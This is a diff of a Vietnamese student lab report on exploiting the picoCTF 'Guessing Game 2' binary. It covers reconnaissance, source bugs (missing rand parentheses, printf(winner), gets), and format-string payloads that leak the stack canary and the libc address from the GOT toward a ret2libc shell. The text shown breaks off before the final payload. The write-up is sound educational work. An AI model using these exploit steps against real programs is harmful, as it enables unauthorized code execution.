@@ -5,30 +5,54 @@
 | TÔ PHƯƠNG ĐAT | 24110086 |
 | TRƯƠNG KHẮC NHẬT PHI | 24110120 |
 
-**Mục tiêu:** `guessing-game-2-vuln` (ELF 32-bit, No PIE, ASLR bật, NX, Full RELRO, Stack Canary)
+- **Mục tiêu:** `guessing-game-2-vuln` (ELF 32-bit, No PIE, ASLR bật, NX, Full RELRO, Stack Canary)
+- **Nguồn:** picoCTF / CyLab Security Academy (CMU) — [learn.cylabacademy.org](https://learn.cylabacademy.org/library?page=1&search=Guessing+Game+2)
+- **Bản web tương tác:** [Báo cáo Khai thác — Guessing Game 2](https://datoxic.github.io/software_labs/)
+- **Kết quả cuối cùng:** Mở được shell `/bin/sh` với đúng quyền của tiến trình bị khai thác (`uid=1000(tophuongdat)` trên môi trường lab local) thông qua **Ret-2-libc**.
 
-**Nguồn:** picoCTF / CyLab Security Academy (CMU) — [learn.cylabacademy.org](https://learn.cylabacademy.org/library?page=1&search=Guessing+Game+2)
+> [!NOTE]
+> **Vì sao bài lab này đáng đọc?** Khác với các bài buffer overflow cơ bản (thường tắt hết cơ chế bảo vệ), chương trình này **bật gần như đầy đủ lớp phòng thủ hiện đại** (`NX`, `Stack Canary`, `Full RELRO`, `ASLR` — chỉ tắt `PIE`). Vì vậy, không có chiêu nào giải quyết được chỉ bằng một bước: bài báo cáo sẽ đi từng bước từ phân tích, do thám cho tới khi **phối hợp 3 lỗi khác loại** thành một chuỗi khai thác hoàn chỉnh — rất sát với tư duy làm việc thực tế.
 
-**Kết quả cuối cùng:** Mở được shell `/bin/sh` với đúng quyền của tiến trình bị khai thác (`uid=1000(tophuongdat)` trên môi trường lab local) thông qua **Ret-2-libc**.
+<details>
+<summary><strong>Mục lục điều hướng nhanh (Pha 0 → Pha 9)</strong></summary>
 
-**Vì sao bài lab này đáng đọc?** Khác với các bài buffer overflow cơ bản (thường tắt hết cơ chế bảo vệ), chương trình này **bật gần như đầy đủ lớp phòng thủ hiện đại** (`NX`, `Stack Canary`, `Full RELRO`, `ASLR` — chỉ tắt `PIE`). Vì vậy, không có chiêu nào giải quyết được chỉ bằng một bước: bài báo cáo sẽ đi từng bước từ phân tích, do thám cho tới khi **phối hợp 3 lỗi khác loại** thành một chuỗi khai thác hoàn chỉnh — rất sát với tư duy làm việc thực tế.
+- [Tóm tắt nhanh](#tóm-tắt-nhanh-cho-người-không-có-thời-gian-đọc-chi-tiết)
+- [Giải thích khái niệm](#giải-thích-khái-niệm)
+- [Cách tiếp cận](#cách-tiếp-cận)
+- [PHA 0 — Trinh sát (Reconnaissance)](#pha-0--trinh-sát-reconnaissance)
+- [PHA 1 — Đọc mã nguồn, khoanh vùng mục tiêu](#pha-1--đọc-mã-nguồn-khoanh-vùng-mục-tiêu)
+- [PHA 2 — Lỗ hổng #1: Bypass đoán số (`get_random`)](#pha-2--lỗ-hổng-1-bypass-đoán-số-get_random)
+- [PHA 3 — Lỗ hổng #2 + #3: Format String + Buffer Overflow trong `win()`](#pha-3--lỗ-hổng-2--3-format-string--buffer-overflow-trong-win)
+- [PHA 4 — Tổng hợp kịch bản tấn công](#pha-4--tổng-hợp-kịch-bản-tấn-công)
+- [PHA 5 — Thực thi: Leak Stack Canary](#pha-5--thực-thi-leak-stack-canary)
+- [PHA 6 — Thực thi: Leak libc base qua "Format-String GOT Leak"](#pha-6--thực-thi-leak-libc-base-qua-kỹ-thuật-format-string-got-leak)
+- [PHA 7 — Tính địa chỉ `system()`, `exit()`, `"/bin/sh"`](#pha-7--tính-địa-chỉ-system-exit-binsh)
+- [PHA 8 — Xác định offset tràn bộ đệm tới Return Address](#pha-8--xác-định-offset-tràn-bộ-đệm-tới-return-address)
+- [PHA 9 — Ráp payload, thực thi và kiểm chứng cuối cùng](#pha-9--ráp-payload-thực-thi-và-kiểm-chứng-cuối-cùng)
+- [Tổng kết chuỗi lỗi](#tổng-kết-chuỗi-lỗi)
+- [Bài học bảo mật & cách vá](#bài-học-bảo-mật--cách-vá)
+
+</details>
+
+---
 
 ## Tóm tắt nhanh (cho người không có thời gian đọc chi tiết)
 
 Chương trình là một trò chơi đoán số: đoán đúng thì được nhập "tên người thắng cuộc". Có 3 lỗi lập trình nằm sẵn trong code:
 
 1. Lập trình viên gõ thiếu dấu ngoặc (`return rand;` thay vì `return rand();`), vô tình làm cho "số cần đoán" **không hề ngẫu nhiên** — luôn là `-2623`. Nhờ vậy ta luôn thắng được trò chơi.
-2. Khi thắng, chương trình in tên người chơi ra màn hình bằng 1 câu lệnh thiếu an toàn (`printf(winner)` thay vì `printf("%s", winner)`). Lỗi này cho phép ta **đọc trộm** những thứ máy tính đang giấu trong bộ nhớ — gồm 1 "con dấu bảo mật" (stack canary) và địa chỉ thật của thư viện hệ thống (libc) đang nằm ở đâu trong RAM (bình thường, địa chỉ này được xáo trộn ngẫu nhiên mỗi lần chạy để chống tấn công — kỹ thuật gọi là ASLR).
+2. Khi thắng, chương trình in tên người chơi ra màn hình bằng 1 câu lệnh thiếu an toàn (`printf(winner)` thay vì `printf("%s", winner)`). Lỗi này cho phép ta **đọc trộm** những thứ máy tính đang giấu trong bộ nhớ — gồm 1 "con dấu bảo mật" (stack canary) và địa chỉ thật của thư viện hệ thống (`libc`) đang nằm ở đâu trong RAM (bình thường, địa chỉ này được xáo trộn ngẫu nhiên mỗi lần chạy để chống tấn công — kỹ thuật gọi là ASLR).
 3. Phần nhập tên cũng không giới hạn độ dài (`gets()`), cho phép ta nhập **tràn ra ngoài vùng nhớ dành cho tên**, ghi đè lên phần điều khiển chương trình chạy tiếp theo ở đâu.
 
-**⇒ Kết hợp cả 3**: thắng trò chơi → đọc trộm "con dấu bảo mật" + vị trí thư viện hệ thống → rồi nhập 1 chuỗi dài đặc biệt để **ép chương trình chạy lệnh mở shell** (`/bin/sh`) thay vì chạy tiếp bình thường. Kết quả: thực thi được shell dưới đúng quyền của tiến trình đang chạy (`uid=1000(tophuongdat)` khi chạy local; nếu binary được chạy dưới quyền `root` trên server thì shell cũng sẽ có quyền `root`).
+> [!IMPORTANT]
+> **Kết hợp cả 3:** thắng trò chơi → đọc trộm "con dấu bảo mật" + vị trí thư viện hệ thống → rồi nhập 1 chuỗi dài đặc biệt để **ép chương trình chạy lệnh mở shell** (`/bin/sh`) thay vì chạy tiếp bình thường. Kết quả: thực thi được shell dưới đúng quyền của tiến trình đang chạy (`uid=1000(tophuongdat)` khi chạy local; nếu binary được chạy dưới quyền `root` trên server thì shell cũng sẽ có quyền `root`).
 
 Phần còn lại của báo cáo giải thích **từng bước vì sao làm được** như vậy, có bằng chứng (lệnh + output thật) đi kèm.
 
 ## Giải thích khái niệm
 
 - **Stack & Return address:** Vùng nhớ tạm lưu biến cục bộ của mỗi hàm cùng **return address** sau khi hàm chạy xong. Đổi được địa chỉ này đồng nghĩa với việc điều khiển được chương trình nhảy tới chỗ mình muốn.
-- **Buffer Overflow:** Chương trình cho phép nhập quá kích thước vùng nhớ dự kiến (ví dụ &gt; 512 byte), khiến dữ liệu thừa ghi đè sang vùng lân cận, bao gồm cả return address.
+- **Buffer Overflow:** Chương trình cho phép nhập quá kích thước vùng nhớ dự kiến (ví dụ > 512 byte), khiến dữ liệu thừa ghi đè sang vùng lân cận, bao gồm cả return address.
 - **Stack Canary:** Giá trị bí mật đặt ngay trước return address; trước khi hàm kết thúc, chương trình kiểm tra xem giá trị này có bị đổi không để chặn tràn bộ đệm. Nếu biết trước được giá trị Canary, kẻ tấn công có thể điền lại cho khớp để vượt qua bước kiểm tra.
 - **NX (No-eXecute):** Đánh dấu Stack chỉ chứa dữ liệu, không cho thực thi như mã lệnh — chặn kiểu tấn công nhét shellcode trực tiếp vào Stack.
 - **ASLR & No PIE:** ASLR xáo trộn ngẫu nhiên vị trí Stack, Heap và thư viện như `libc` mỗi lần chạy. Tuy nhiên bài này tắt PIE (**No PIE**), nên địa chỉ các segment thuộc chính file thực thi vẫn cố định.
@@ -36,24 +60,24 @@ Phần còn lại của báo cáo giải thích **từng bước vì sao làm đ
 - **Format String:** Khi `printf(input)` dùng trực tiếp chuỗi người dùng nhập làm chuỗi định dạng, các ký tự như `%x`, `%s` sẽ bị hiểu nhầm là tham số định dạng, khiến `printf` đọc và in ra dữ liệu từ bộ nhớ.
 - **ret2libc:** Thay vì tự viết mã độc (bị NX chặn), kẻ tấn công ghi đè return address để nhảy thẳng vào hàm hợp lệ có sẵn trong thư viện `libc` (như `system("/bin/sh")`).
 
-## **Cách tiếp cận**
+## Cách tiếp cận
 
 - Báo cáo này mô phỏng đúng quy trình giống một hacker ngoài đời — không lao thẳng vào source code, mà **trinh sát**, rồi mới **thu hẹp dần** phạm vi nghi vấn, **xác định lỗ hổng**, và cuối cùng **tổng hợp thành kịch bản tấn công**.
 - Mỗi phần tuân theo cấu trúc: **Đặt vấn đề → Phân tích → Kết luận → Kiểm chứng**, để không bước nào được chấp nhận nếu chưa có bằng chứng thực nghiệm đi kèm.
 
 ---
 
-# PHA 0 — TRINH SÁT (Reconnaissance)
+## PHA 0 — TRINH SÁT (Reconnaissance)
 
-## Đặt vấn đề
+### Đặt vấn đề
 
 Trong thực tế, một kẻ tấn công không được cấp sẵn Makefile hay thông tin các cờ bảo vệ. Dù đề bài này có đính kèm Makefile, nguyên tắc nghiệp vụ là **không tin tuyệt đối** vào nó — mọi kết luận về cơ chế bảo vệ phải được xác minh trực tiếp trên binary.
 
 Câu hỏi cần trả lời trước khi đọc một dòng code nào: *Binary này chạy trên kiến trúc gì, và nó được bảo vệ bằng những cơ chế nào (NX, RELRO, Canary, PIE/ASLR)?*
 
-## Phân tích
+### Phân tích
 
-### 1. Xác định kiến trúc & thông tin tổng quan
+#### 1. Xác định kiến trúc & thông tin tổng quan
 
 ```bash
 tophuongdat@DESKTOP-AJJM6D1:~/software_labs$ file guessing-game-2-vuln
@@ -69,7 +93,10 @@ guessing-game-2-vuln: ELF 32-bit LSB executable, Intel i386, version 1 (SYSV), d
 | `interpreter /lib/ld-linux.so.2` | Trình nạp động chạy trước `main()` |
 | `not stripped` | Còn giữ tên hàm gốc — thuận lợi để phân tích |
 
-### 2. NX + RELRO — qua Program Headers
+#### 2. NX + RELRO — qua Program Headers
+
+<details>
+<summary>Xem output đầy đủ của <code>readelf -l guessing-game-2-vuln</code></summary>
 
 ```bash
 tophuongdat@DESKTOP-AJJM6D1:~/software_labs$ readelf -l guessing-game-2-vuln
@@ -94,11 +121,13 @@ Program Headers:
   GNU_RELRO      0x002ebc 0x0804bebc 0x0804bebc 0x00144 0x00144 R   0x1
 ```
 
-- `GNU_STACK` **(**`RW`**, không có** `E`**) → Bật NX:** Stack chỉ được phép đọc/ghi dữ liệu, **không được chạy như mã lệnh**. Vì vậy không thể nhét shellcode vào Stack để chạy trực tiếp.
-- `GNU_RELRO` **(**`R`**, đi kèm cờ** `BIND_NOW`**) → Full RELRO:** Ngay khi chương trình nạp xong địa chỉ các hàm thư viện, bảng GOT sẽ bị khóa thành **chỉ đọc**. Hệ quả là ta không sửa được GOT để đổi hướng hàm, nhưng vẫn **đọc** được để leak địa chỉ `libc`.
-- **Các đoạn** `LOAD` **tách quyền rõ ràng:** Phần code chỉ cho đọc và chạy (`R E`), phần dữ liệu chỉ cho đọc và ghi (`RW`), phần hằng số chỉ cho đọc (`R`). Không có vùng nào vừa sửa được vừa chạy được, đúng với tinh thần của NX.
+</details>
 
-### 3. Stack Canary
+- **`GNU_STACK` (`RW`, không có `E`) → Bật NX:** Stack chỉ được phép đọc/ghi dữ liệu, **không được chạy như mã lệnh**. Vì vậy không thể nhét shellcode vào Stack để chạy trực tiếp.
+- **`GNU_RELRO` (`R`, đi kèm cờ `BIND_NOW`) → Full RELRO:** Ngay khi chương trình nạp xong địa chỉ các hàm thư viện, bảng GOT sẽ bị khóa thành **chỉ đọc**. Hệ quả là ta không sửa được GOT để đổi hướng hàm, nhưng vẫn **đọc** được để leak địa chỉ `libc`.
+- **Các đoạn `LOAD` tách quyền rõ ràng:** Phần code chỉ cho đọc và chạy (`R E`), phần dữ liệu chỉ cho đọc và ghi (`RW`), phần hằng số chỉ cho đọc (`R`). Không có vùng nào vừa sửa được vừa chạy được, đúng với tinh thần của NX.
+
+#### 3. Stack Canary
 
 ```bash
 tophuongdat@DESKTOP-AJJM6D1:~/software_labs$ readelf -sW guessing-game-2-vuln | grep stack_chk_fail
@@ -109,14 +138,14 @@ tophuongdat@DESKTOP-AJJM6D1:~/software_labs$ readelf -sW guessing-game-2-vuln | 
 
 Sự hiện diện của `__stack_chk_fail` (được `ld.so` điền địa chỉ thật lúc chạy) và hàm bọc nội bộ `__stack_chk_fail_local` khẳng định **Stack Canary đang bật**.
 
-### 4. PIE / ASLR
+#### 4. PIE / ASLR
 
 ```bash
 readelf -h guessing-game-2-vuln | grep Type   # -> Type: EXEC (không phải DYN) => No PIE
 cat /proc/sys/kernel/randomize_va_space       # -> 2 => ASLR bật đầy đủ (stack/heap/libc)
 ```
 
-## Kết luận
+### Kết luận
 
 | Cơ chế | Trạng thái | Ý nghĩa |
 | --- | --- | --- |
@@ -130,15 +159,16 @@ cat /proc/sys/kernel/randomize_va_space       # -> 2 => ASLR bật đầy đủ 
 
 ---
 
-# PHA 1 — ĐỌC MÃ NGUỒN, KHOANH VÙNG MỤC TIÊU
+## PHA 1 — ĐỌC MÃ NGUỒN, KHOANH VÙNG MỤC TIÊU
 
-## Đặt vấn đề
+### Đặt vấn đề
 
 Đã biết hàng rào phòng thủ, giờ cần biết **logic chương trình** để tìm nơi hàng rào có khe hở.
 
-## Phân tích
+### Phân tích
 
-Đoạn code trung tâm (`guessing-game-2-vuln.c`):
+<details open>
+<summary>Mã nguồn trung tâm (<code>guessing-game-2-vuln.c</code>)</summary>
 
 ```c
 #define BUFSIZE 512
@@ -189,25 +219,26 @@ int main(int argc, char **argv) {
 }
 ```
 
-## Kết luận
+</details>
+
+### Kết luận
 
 - Ý đồ thiết kế: sinh 1 số ngẫu nhiên (1 – 4096), người chơi đoán qua `fgets()` + `atol()`, đoán đúng thì vào `win()`.
 - Có 2 điểm khả nghi cần đào sâu:
-
-1. `get_random()` — cú pháp `return rand;` (thiếu `()`) trông như lỗi gõ nhầm của lập trình viên.
-2. `win()` — dùng `gets()` không giới hạn độ dài và `printf(winner)` không có `"%s"`.
+  1. `get_random()` — cú pháp `return rand;` (thiếu `()`) trông như lỗi gõ nhầm của lập trình viên.
+  2. `win()` — dùng `gets()` không giới hạn độ dài và `printf(winner)` không có `"%s"`.
 
 ---
 
-# PHA 2 — LỖ HỔNG #1: BYPASS ĐOÁN SỐ (`get_random`)
+## PHA 2 — LỖ HỔNG #1: BYPASS ĐOÁN SỐ (`get_random`)
 
-## Đặt vấn đề
+### Đặt vấn đề
 
 Nếu `rand` là một *hàm sinh số ngẫu nhiên thật*, việc đoán trúng `ans` một cách ổn định là bất khả thi do xác suất rất thấp (chỉ `1/4096` ở mỗi lần đoán, không đủ để lặp lại nhiều lượt trong cùng một tiến trình). Nhưng cú pháp `return rand;` rất đáng ngờ — cần xác minh nó **có thực sự ngẫu nhiên hay không và gây ra hậu quả gì**.
 
-## Phân tích
+### Phân tích
 
-### Bước 1 — `get_random()` không gọi `rand()`, chỉ lấy địa chỉ của nó
+#### Bước 1 — `get_random()` không gọi `rand()`, chỉ lấy địa chỉ của nó
 
 ```bash
 tophuongdat@DESKTOP-AJJM6D1:~/software_labs$ objdump -d -M intel guessing-game-2-vuln | grep -A 7 "<get_random>:"
@@ -223,7 +254,7 @@ tophuongdat@DESKTOP-AJJM6D1:~/software_labs$ objdump -d -M intel guessing-game-2
 
 Không có lệnh `call rand` nào — chỉ có `mov eax, DWORD PTR [eax+0x3c]`, tức là **đọc giá trị tại một ô nhớ** là GOT entry của `rand` rồi trả về **giá trị đó** → không gọi hàm. Đây chính xác là hệ quả của thiếu dấu `()`.
 
-### Bước 2 — ASLR dịch chuyển libc theo bội số trang nhớ (`0x1000`)
+#### Bước 2 — ASLR dịch chuyển libc theo bội số trang nhớ (`0x1000`)
 
 ```bash
 tophuongdat@DESKTOP-AJJM6D1:~/software_labs$ ldd guessing-game-2-vuln | grep libc
@@ -235,9 +266,9 @@ tophuongdat@DESKTOP-AJJM6D1:~/software_labs$ ldd guessing-game-2-vuln | grep lib
         ... (nhiều lần khác, luôn tận cùng bằng 000)
 ```
 
-→ Mỗi lần chạy, base address của libc đổi, nhưng **luôn là bội số của** `0x1000` — đây là cơ chế ASLR trên Linux → dịch chuyển bội kích thước của trang nhớ (ở đây là 4096 byte).
+→ Mỗi lần chạy, base address của libc đổi, nhưng **luôn là bội số của `0x1000`** — đây là cơ chế ASLR trên Linux → dịch chuyển theo bội kích thước của trang nhớ (ở đây là 4096 byte).
 
-### Bước 3 — Offset của `rand` bên trong libc là hằng số
+#### Bước 3 — Offset của `rand` bên trong libc là hằng số
 
 ```bash
 tophuongdat@DESKTOP-AJJM6D1:~/software_labs$ readelf -s guessing-game-2-libc.so.6 | grep " rand@@"
@@ -246,7 +277,7 @@ tophuongdat@DESKTOP-AJJM6D1:~/software_labs$ readelf -s guessing-game-2-libc.so.
 
 `0x000405c0` là **offset (khoảng cách cố định)** từ địa chỉ gốc `libc_base` tới hàm `rand`. Dù ASLR có đổi `libc_base` mỗi lần chạy, khoảng cách này vẫn không đổi (vì cùng file `libc.so.6`), nên luôn có: `libc_base = rand - 0x000405c0`.
 
-### Bước 4 — Ghép lại: vì sao `ans` luôn ra `-2623`
+#### Bước 4 — Ghép lại: vì sao `ans` luôn ra `-2623`
 
 - Địa chỉ ngay lúc chạy chương trình của `rand` = `libc_base + 0x405c0`. Vì `libc_base` tận cùng `000`, địa chỉ này luôn có dạng `0xf7...5c0`.
 - `get_random()` trả về giá trị này dưới kiểu `long` có dấu. Vì bit cao nhất = `1` (bắt đầu bằng `f`), nó được hiểu là **số âm**.
@@ -254,21 +285,25 @@ tophuongdat@DESKTOP-AJJM6D1:~/software_labs$ readelf -s guessing-game-2-libc.so.
 - Với số âm, `%` trong C trả phần dư âm: `1472 − 4096 = −2624`.
 - Cộng `1` theo công thức `(get_random() % 4096) + 1` → `ans = −2623`.
 
-## Kết luận
+### Kết luận
 
 `ans` trong `do_stuff()` **không hề ngẫu nhiên** — nó luôn cố định bằng `-2623` với cùng 1 bản `libc.so.6`, bất kể ASLR chạy lại bao nhiêu lần. Đây là điều kiện **cần** để vào được `win()`.
 
-## Kiểm chứng
+### Kiểm chứng
 
 Chạy thử với **bộ thư viện đi kèm đề bài** (`guessing-game-2-ld-linux.so.2` + `libc.so.6` trỏ tới `guessing-game-2-libc.so.6`):
 
-![](./report.assets/image.png)Ngược lại, nếu chạy trực tiếp `./guessing-game-2-vuln` (dùng `libc` mặc định của hệ thống):
+![Chạy với libc đi kèm đề bài: -2623 thắng](./report.assets/image.png)
 
-![](./report.assets/image-2.png)\---
+Ngược lại, nếu chạy trực tiếp `./guessing-game-2-vuln` (dùng `libc` mặc định của hệ thống):
 
-# PHA 3 — LỖ HỔNG #2 + #3: FORMAT STRING + BUFFER OVERFLOW TRONG `win()`
+![Chạy với libc hệ thống: -2623 báo Nope](./report.assets/image-2.png)
 
-## Đặt vấn đề
+---
+
+## PHA 3 — LỖ HỔNG #2 + #3: FORMAT STRING + BUFFER OVERFLOW TRONG `win()`
+
+### Đặt vấn đề
 
 Khi vào được `win()` lúc này mới có giá trị. Ta phát hiện được hai dòng đáng ngờ:
 
@@ -283,9 +318,9 @@ void win() {
 }
 ```
 
-Nhưng ở phía trên ta đã biêt được rằng **NX** chặn chạy shellcode trên stack, và **Canary** chặn tràn bộ đệm đơn thuần. **→ Vậy làm sao khai thác được 2 lỗi này mà không bị chặn?**
+Nhưng ở phía trên ta đã biết được rằng **NX** chặn chạy shellcode trên stack, và **Canary** chặn tràn bộ đệm đơn thuần. **→ Vậy làm sao khai thác được 2 lỗi này mà không bị chặn?**
 
-## Phân tích
+### Phân tích
 
 - `gets(winner)` → **Buffer Overflow kinh điển**, không giới hạn độ dài input, có thể ghi đè tới tận return address.
 - `printf(winner)` → **Format String Vulnerability**: `winner` là dữ liệu người dùng, được truyền thẳng làm *format string* thay vì tham số (`printf("%s", winner)`). Kẻ tấn công có thể nhúng `%x`, `%s`, `%n`... vào input để điều khiển `printf` đọc/ghi bộ nhớ tùy ý.
@@ -300,20 +335,22 @@ while (1) {
 }
 ```
 
-→ Vì cứ ở trong vòng lặp while vô tận nên những thông tin mà ta có được sẽ vẫn còn giá trị hiệu lực và không sợ bị các kiến trúc bảo vệ làm các giá trị đó bị phế, mất tác dụng
+→ Vì cứ ở trong vòng lặp `while(1)` vô tận nên những thông tin mà ta có được sẽ vẫn còn giá trị hiệu lực và không sợ bị các kiến trúc bảo vệ làm các giá trị đó bị phế, mất tác dụng.
 
-## Kết luận
+### Kết luận
 
 Kết hợp `while(1)` + `printf(winner)` + `gets(winner)` cho phép:
 
 1. Dùng `printf(winner)` (lần 1) để **leak thông tin cần thiết** (canary, địa chỉ libc) mà không làm crash chương trình.
 2. Dùng `gets(winner)` (lần 2) để **tràn bộ đệm có kiểm soát**, ghi đè return address bằng địa chỉ đã tính được ở bước 1.
 
-![Sơ đồ 3 lần gọi win() trong cùng 1 tiến trình](./report.assets/image-9.png)*Nói dễ hiểu: vì cả 3 lượt đều nằm trong cùng một lần chạy chương trình (nhờ vòng lặp* `while(1)`*), nên giá trị Canary và* `libc_base` *đọc được ở lượt đầu vẫn dùng lại ngon lành ở lượt cuối.*
+![Sơ đồ 3 lần gọi win() trong cùng 1 tiến trình](./report.assets/image-9.png)
+
+*Nói dễ hiểu: vì cả 3 lượt đều nằm trong cùng một lần chạy chương trình (nhờ vòng lặp `while(1)`), nên giá trị Canary và `libc_base` đọc được ở lượt đầu vẫn dùng lại ngon lành ở lượt cuối.*
 
 ---
 
-# PHA 4 — TỔNG HỢP KỊCH BẢN TẤN CÔNG
+## PHA 4 — TỔNG HỢP KỊCH BẢN TẤN CÔNG
 
 - **Giai đoạn A** (`get_random()` bug) — điều kiện **cần** để chạm được `win()`: gửi `-2623`.
 - **Giai đoạn B** (`printf(winner)`, lần 1 trong `win()`) — **do thám**: leak Stack Canary + leak địa chỉ libc.
@@ -321,20 +358,23 @@ Kết hợp `while(1)` + `printf(winner)` + `gets(winner)` cho phép:
 
 ---
 
-# PHA 5 — THỰC THI: LEAK STACK CANARY
+## PHA 5 — THỰC THI: LEAK STACK CANARY
 
-## Đặt vấn đề
+### Đặt vấn đề
 
 Muốn thành công buffer-overflow chèn lên tới được return address mà không bị `__stack_chk_fail` chặn đứng, phải biết **chính xác giá trị canary** để điền đúng vào payload.
 
-## Phân tích
+### Phân tích
 
-### Xác nhận vị trí canary bằng GDB
+#### Xác nhận vị trí canary bằng GDB
 
 ```bash
 gdb ./guessing-game-2-vuln
 (gdb) disas win
 ```
+
+<details open>
+<summary>Disassembly phần kiểm tra Stack Canary trong <code>win()</code></summary>
 
 ```asm
 0x0804931e <+0>:     push   ebp
@@ -359,43 +399,50 @@ gdb ./guessing-game-2-vuln
 0x080493ae <+144>:   ret
 ```
 
+</details>
+
 - **Đầu hàm**: `gs:0x14` (giá trị bí mật hệ thống) được copy vào `[ebp-0xc]` — đây chính là canary được "cắm cọc".
 - **Cuối hàm**: đọc lại `[ebp-0xc]`, trừ cho `gs:0x14`. Nếu `== 0` → `ret` bình thường; nếu khác → gọi `__stack_chk_fail_local` (crash có kiểm soát).
 - Buffer `winner` nằm tại `[ebp-0x20c]`. Khoảng cách từ đầu buffer tới canary: `0x20c − 0xc = 0x200 = 512` byte — **đúng bằng** `BUFSIZE`, tức canary nằm ngay sau byte cuối cùng của buffer.
 
-### Xác định offset `%N$x` để đi tới đúng chỗ trong stack đang lưu canary — bằng format string `printf(winner)`
+#### Xác định offset `%N$x` để đi tới đúng chỗ trong stack đang lưu canary — bằng format string `printf(winner)`
 
 Lúc `printf(winner)` được gọi, ta chưa biết khoảng cách trên stack từ `esp` tới đầu bộ đệm `winner` là bao nhiêu. Cách đơn giản nhất là đặt một chuỗi đánh dấu dễ thấy như `AAAA` = `0x41414141` ở đầu input rồi dùng `%x`/`%p` quét stack để tìm đúng vị trí thứ tự của nó:
 
-![](./report.assets/image-3.png)Đếm từ trái sang phải trong kết quả in ra, ta thấy `AAAA` (`0x41414141`) nằm đúng ở **vị trí thứ 7** — tức là `%7$x` hay `%7$s` sẽ đọc đúng vào **4 byte đầu tiên của bộ đệm** `winner` (ta sẽ dùng lại vị trí này ở Pha 6 để leak GOT).
+![Quét stack bằng marker AAAA.%x...](./report.assets/image-3.png)
 
-*(Trong ảnh trên hiện* `414141c3` *là do đầu input dính 1 byte lạ; nếu gõ sạch* `AAAA` *thì sẽ ra đúng* `41414141` *ở ô thứ 7.)*
+Đếm từ trái sang phải trong kết quả in ra, ta thấy `AAAA` (`0x41414141`) nằm đúng ở **vị trí thứ 7** — tức là `%7$x` hay `%7$s` sẽ đọc đúng vào **4 byte đầu tiên của bộ đệm `winner`** (ta sẽ dùng lại vị trí này ở Pha 6 để leak GOT).
+
+*(Trong ảnh trên hiện `414141c3` là do đầu input dính 1 byte lạ; nếu gõ sạch `AAAA` thì sẽ ra đúng `41414141` ở ô thứ 7.)*
 
 Vì `winner` dài 512 byte (tương đương **128 ô** 4 byte), ta nhẩm nhanh vị trí của Canary nằm ngay sau `winner` là `7 + 128 = 135` → tương ứng với `%135$x`.
 
-> **Lưu ý nhỏ:** Số `N` trong `%N$x` chỉ đơn giản là **số thứ tự ô mà** `printf` **đếm được** tính từ lúc nó bắt đầu đọc stack, **không phải** khoảng cách từ `EBP` của hàm `win()`. Vì vậy, cách nhanh và chắc chắn nhất để tìm đúng vị trí luôn là gửi chuỗi đánh dấu (`AAAA`) rồi đếm trực tiếp như trên.
+> [!WARNING]
+> Số `N` trong `%N$x` chỉ đơn giản là **số thứ tự ô mà `printf` đếm được** tính từ lúc nó bắt đầu đọc stack, **không phải** khoảng cách từ `EBP` của hàm `win()`. Vì vậy, cách nhanh và chắc chắn nhất để tìm đúng vị trí luôn là gửi chuỗi đánh dấu (`AAAA`) rồi đếm trực tiếp như trên.
 
-## Kết luận
+### Kết luận
 
 Canary được leak bằng payload `%135$x` → Tức là nhảy lên 135 ô để đọc giá trị tại đó.
 
-## Kiểm chứng
+### Kiểm chứng
 
-![](./report.assets/image-4.png)\---
+![Leak Canary thành công bằng %135$x](./report.assets/image-4.png)
 
-# PHA 6 — THỰC THI: LEAK LIBC BASE QUA KỸ THUẬT "FORMAT-STRING GOT LEAK"
+---
 
-## Đặt vấn đề
+## PHA 6 — THỰC THI: LEAK LIBC BASE QUA KỸ THUẬT "FORMAT-STRING GOT LEAK"
 
-Vượt qua được Canary vẫn còn một rào cản nữa là **ASLR trên** `libc`: muốn gọi `system("/bin/sh")` thì phải biết `libc_base` (địa chỉ gốc của `libc`), nhưng con số này bị xáo trộn mỗi lần chạy.
+### Đặt vấn đề
+
+Vượt qua được Canary vẫn còn một rào cản nữa là **ASLR trên `libc`**: muốn gọi `system("/bin/sh")` thì phải biết `libc_base` (địa chỉ gốc của `libc`), nhưng con số này bị xáo trộn mỗi lần chạy.
 
 **Ý tưởng:** Vì chương trình tắt PIE (**No PIE**), vị trí các vùng trong file ELF không đổi giữa các lần chạy — đồng nghĩa **địa chỉ từng ô trong bảng GOT luôn cố định** (luôn biết chính xác ô nào tương ứng với hàm nào). Thứ duy nhất thay đổi do ASLR là **giá trị nằm bên trong ô đó**, chính là địa chỉ thật của hàm `libc` khi chương trình đang chạy.
 
 Vì vậy, ta chỉ cần đặt địa chỉ cố định của một ô GOT vào input, rồi lợi dụng lỗi `printf()` (với `%7$s`) để **đọc giá trị đang nằm tại địa chỉ đó** → từ địa chỉ thật của hàm, trừ đi offset cố định là ra `libc_base`.
 
-## Phân tích
+### Phân tích
 
-### Bước 1 — Tìm địa chỉ ô GOT của `rand`
+#### Bước 1 — Tìm địa chỉ ô GOT của `rand`
 
 ```bash
 tophuongdat@DESKTOP-AJJM6D1:~/software_labs$ readelf -r guessing-game-2-vuln | grep "rand"
@@ -408,32 +455,27 @@ tophuongdat@DESKTOP-AJJM6D1:~/software_labs$ readelf -r guessing-game-2-vuln | g
 
 | Loại | Dùng cho | Khi nào được điền địa chỉ thật? |
 | --- | --- | --- |
-| `R_386_JUMP_SLOT` (`printf`, `gets`...) | Hàm được gọi bình thường | Thường chỉ điền khi hàm được **gọi lần đầu** *(riêng bài này có bật* `BIND_NOW` *nên được điền luôn từ đầu)* |
+| `R_386_JUMP_SLOT` (`printf`, `gets`...) | Hàm được gọi bình thường | Thường chỉ điền khi hàm được **gọi lần đầu** *(riêng bài này có bật `BIND_NOW` nên được điền luôn từ đầu)* |
 | `R_386_GLOB_DAT` (`rand`, `stdin`, `stdout`) | Biến hoặc hàm bị lấy địa chỉ trực tiếp | Luôn được điền **ngay lúc chương trình khởi động**, trước cả `main()` |
 
 → Vì `rand` là loại `R_386_GLOB_DAT`, ô GOT của nó **chắc chắn đã chứa sẵn địa chỉ thật** từ đầu — đọc lúc nào cũng có giá trị chuẩn, không lo gặp ô rỗng.
 
-### Bước 2 — Chèn địa chỉ GOT vào buffer, dùng `%7$s` để đọc giá trị tại địa chỉ
+#### Bước 2 — Chèn địa chỉ GOT vào buffer, dùng `%7$s` để đọc giá trị tại địa chỉ
 
-- Ở Pha 5 ta đã biết **ô thứ 7** tương ứng đúng với **4 byte đầu của bộ đệm** `winner`. Giờ ta đặt địa chỉ ô GOT của `rand` (`0x0804bff8`) vào đúng 4 byte đầu đó rồi nối thêm `%7$s`:
